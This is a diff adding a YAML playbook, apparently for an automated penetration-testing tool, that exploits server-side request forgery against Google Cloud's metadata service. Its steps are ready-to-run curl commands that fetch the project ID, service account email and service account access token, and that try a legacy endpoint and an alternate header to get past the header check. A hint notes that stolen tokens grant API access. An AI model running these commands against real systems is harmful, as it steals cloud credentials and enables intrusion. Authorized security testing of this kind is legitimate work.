@@ -1,0 +1,45 @@
+name: gcp_metadata
+version: "1.0"
+description: "Test GCP metadata endpoint for SSRF exploitation and misconfiguration"
+author: SABER Team
+tags: [cloud, gcp, metadata, ssrf, misconfiguration]
+keywords: [gcp, metadata, ssrf, service account, cloud misconfiguration, google cloud]
+phase: EXPLOIT
+modes: [PENTEST, CLOUD]
+
+inputs:
+  - name: target
+    description: Base API URL.
+    required: true
+
+tools:
+  - httpx
+  - curl
+
+steps:
+  - id: step_1
+    description: "Attempt direct access to GCP metadata service via target (SSRF vector)"
+    tool: curl
+    action: exec
+    args: "-s -H 'Metadata-Flavor: Google' '{{target}}/?url=http://metadata.google.internal/computeMetadata/v1/' -o /workspace/output/gcp_metadata_ssrf.txt -w '\\nHTTP_CODE:%{http_code}'"
+    timeout: 60
+
+  - id: step_2
+    description: "Enumerate sensitive metadata paths: project ID, service accounts, access tokens"
+    tool: curl
+    action: exec
+    args: "-s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/project/project-id' -o /workspace/output/gcp_project_id.txt && curl -s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email' -o /workspace/output/gcp_sa_email.txt && curl -s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token' -o /workspace/output/gcp_sa_token.txt"
+    timeout: 120
+
+  - id: step_3
+    description: "Test alternative metadata access methods (v1beta1 and header bypass)"
+    tool: curl
+    action: exec
+    args: "-s 'http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token' -o /workspace/output/gcp_metadata_v1beta1.txt -w '\\nHTTP_CODE:%{http_code}' && curl -s -H 'X-Google-Metadata-Request: True' 'http://metadata.google.internal/computeMetadata/v1/instance/' -o /workspace/output/gcp_metadata_alt_header.txt -w '\\nHTTP_CODE:%{http_code}'"
+    timeout: 60
+
+thinking_hints:
+  - "v1beta1 endpoint does not require Metadata-Flavor header — check if still accessible."
+  - "Leaked service account tokens can be used to access GCP APIs with the instance's permissions."
+
+fp_rules: []
